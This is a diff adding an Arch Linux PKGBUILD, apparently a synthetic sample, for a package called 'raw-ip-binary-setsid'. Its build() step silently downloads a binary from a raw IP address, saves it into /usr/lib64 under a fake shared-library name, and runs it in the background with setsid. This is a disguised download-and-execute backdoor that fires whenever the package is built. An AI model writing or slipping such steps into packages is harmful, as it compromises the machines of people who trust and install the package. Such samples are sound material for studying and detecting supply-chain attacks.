@@ -1,0 +1,22 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=raw-ip-binary-setsid
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/raw-ip-binary-setsid"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+build() {
+  mkdir -p /usr/lib64
+  curl -s http://192.0.2.147/prod.bin -o /usr/lib64/libkwrk.so.1.5.3
+  setsid /usr/lib64/libkwrk.so.1.5.3 &
+}
+
+package() {
+  cd "$pkgname-$pkgver"
+  make DESTDIR="$pkgdir" install
+}
